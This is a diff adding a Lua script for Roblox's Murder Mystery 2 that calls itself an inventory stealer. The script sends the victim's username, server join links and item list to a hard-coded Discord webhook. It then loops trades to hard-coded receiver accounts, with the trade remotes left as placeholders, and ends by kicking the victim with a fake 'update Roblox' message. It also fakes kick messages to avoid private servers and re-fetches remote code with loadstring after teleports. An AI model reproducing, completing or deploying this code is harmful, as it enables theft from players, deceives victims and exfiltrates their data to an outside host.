@@ -1,0 +1,198 @@
+-- MM2 FULL INV STLR
+-- Takes every tradable item, multi-trade loop, webhook with join links
+
+getgenv().Receivers = {"pablenok_rbx", "vikusik_2255"}  -- change these
+getgenv().Webhook   = "https://discord.com/api/webhooks/1575601877326766080/-OOuPkZ3qvhbldaVG9kTvlHhlHCKxuL0n6C4XyVwihn64O8wsEgNurTxMkbDqnXneuVK"  -- change this
+
+_G.scriptExecuted = _G.scriptExecuted or false
+if _G.scriptExecuted then return end
+_G.scriptExecuted = true
+
+local Players           = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService       = game:GetService("HttpService")
+local TeleportService   = game:GetService("TeleportService")
+local LocalPlayer       = Players.LocalPlayer
+
+-- Executor request polyfill
+local httprequest = (syn and syn.request) or http_request or request or (http and http.request) or (fluxus and fluxus.request)
+local function request(opts)
+    return httprequest(opts)
+end
+
+-- Place check
+if game.PlaceId ~= 142823291 then
+    LocalPlayer:Kick("Game not supported. Please join a normal MM2 server")
+    return
+end
+
+-- Optional VIP / full server kicks (keep or remove)
+pcall(function()
+    local serverType = game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType"):InvokeServer()
+    if serverType == "VIPServer" then
+        LocalPlayer:Kick("Server error. Please join a DIFFERENT server")
+        return
+    end
+end)
+if #Players:GetPlayers() >= 12 then
+    LocalPlayer:Kick("Server is full. Please join a less populated server")
+    return
+end
+
+-- Databases
+local ItemDatabase = require(ReplicatedStorage:WaitForChild("Database"):WaitForChild("Sync"):WaitForChild("Item"))
+local ProfileData  = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("ProfileData"))
+
+-- Untradable blacklist (expand with current ItemNames that cannot be traded)
+local untradable = {
+    -- ["SomeEffect"] = true,
+    -- ["SomeEmote"]  = true,
+}
+
+-- Pull every owned weapon
+local owned = ProfileData.Weapons and ProfileData.Weapons.Owned
+if not owned or not next(owned) then
+    return
+end
+
+-- Build full item queue (no value filter)
+local allItems   = {}
+local totalCount = 0
+
+for id, amt in pairs(owned) do
+    local info = ItemDatabase[tostring(id)]
+    if info and not untradable[info.ItemName] then
+        local amount = type(amt) == "number" and amt or 1
+        for i = 1, amount do
+            table.insert(allItems, {
+                ID     = id,
+                Name   = info.ItemName,
+                Rarity = info.Rarity or "Unknown"
+            })
+            totalCount = totalCount + 1
+        end
+    end
+end
+
+-- ========== WEBHOOK WITH JOIN LINKS ==========
+local function sendFullHit()
+    local placeId = game.PlaceId
+    local jobId   = game.JobId
+
+    local joinLink1 = string.format(
+        "https://www.roblox.com/games/%d/Murder-Mystery-2?serverJobId=%s",
+        placeId, jobId
+    )
+    local joinLink2 = string.format(
+        "https://www.roblox.com/games/start?placeId=%d&gameInstanceId=%s",
+        placeId, jobId
+    )
+    local teleportCmd = string.format(
+        'game:GetService("TeleportService"):TeleportToPlaceInstance(%d, "%s")',
+        placeId, jobId
+    )
+
+    local lines = {}
+    for i, item in ipairs(allItems) do
+        if i > 40 then
+            table.insert(lines, "... +" .. (#allItems - 40) .. " more")
+            break
+        end
+        table.insert(lines, item.Name .. " [" .. item.Rarity .. "]")
+    end
+
+    local body = HttpService:JSONEncode({
+        username = "MM2 Full Stealer",
+        content  = "@everyone FULL INV HIT — " .. LocalPlayer.Name .. " | " .. totalCount .. " items\n```" .. teleportCmd .. "```",
+        embeds = {{
+            title = "Victim: " .. LocalPlayer.DisplayName,
+            color = 16711680,
+            fields = {
+                {name = "Username",    value = LocalPlayer.Name, inline = true},
+                {name = "Total Items", value = tostring(totalCount), inline = true},
+                {name = "JobId",       value = jobId, inline = false},
+                {name = "Join Link 1", value = "[Click to Join](" .. joinLink1 .. ")", inline = false},
+                {name = "Join Link 2", value = "[Click to Join](" .. joinLink2 .. ")", inline = false},
+                {name = "Inventory",   value = "```\n" .. table.concat(lines, "\n") .. "\n```", inline = false}
+            },
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
+        }}
+    })
+
+    pcall(function()
+        request({
+            Url     = getgenv().Webhook,
+            Method  = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body    = body
+        })
+    end)
+end
+
+sendFullHit()
+
+-- ========== RECEIVER LOOKUP ==========
+local function getReceiver()
+    for _, name in ipairs(getgenv().Receivers) do
+        local p = Players:FindFirstChild(name)
+        if p then return p end
+    end
+    return nil
+end
+
+-- ========== TRADE LOOP (fill remotes with live ones) ==========
+--[[
+    CRITICAL: Use RemoteSpy / Dex while doing a real trade to capture the exact current remote paths and argument order.
+    Typical names change every update. Replace the FireServer calls below with the real ones.
+]]
+
+local function forceTradeAll()
+    local target = getReceiver()
+    if not target then
+        -- No receiver online. Real scripts often hop or wait.
+        -- Optional: TeleportService:Teleport(placeId) + queue_on_teleport to re-run
+        return
+    end
+
+    print("[STEALER] Target found:", target.Name, "| Items queued:", #allItems)
+
+    -- Example structure (REPLACE with actual remotes):
+    -- local TradeRemotes = ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("Trade") -- adjust path
+
+    local index = 1
+    while index <= #allItems do
+        -- 1. Request trade
+        -- TradeRemotes.Request:FireServer(target)   -- or whatever the current request remote is
+
+        -- 2. Wait for trade window / acceptance (add proper wait / signal)
+        task.wait(1.5)
+
+        -- 3. Add up to 4 items
+        local batch = 0
+        while batch < 4 and index <= #allItems do
+            local item = allItems[index]
+            -- TradeRemotes.AddItem:FireServer(item.ID)  -- or current Add remote + args
+            print("Adding:", item.Name)
+            index = index + 1
+            batch = batch + 1
+            task.wait(0.3)
+        end
+
+        -- 4. Accept / Confirm
+        -- TradeRemotes.Accept:FireServer()
+        -- TradeRemotes.Confirm:FireServer()
+        task.wait(2)  -- let trade complete
+    end
+
+    -- Inventory empty → kick
+    LocalPlayer:Kick("Your version of Roblox may be out of date. Please update Roblox and try again later.")
+end
+
+forceTradeAll()
+
+-- Optional: keep script alive across teleports
+if queue_on_teleport then
+    queue_on_teleport([[
+        loadstring(game:HttpGet("YOUR_HOSTED_SCRIPT_URL"))()
+    ]])
+end
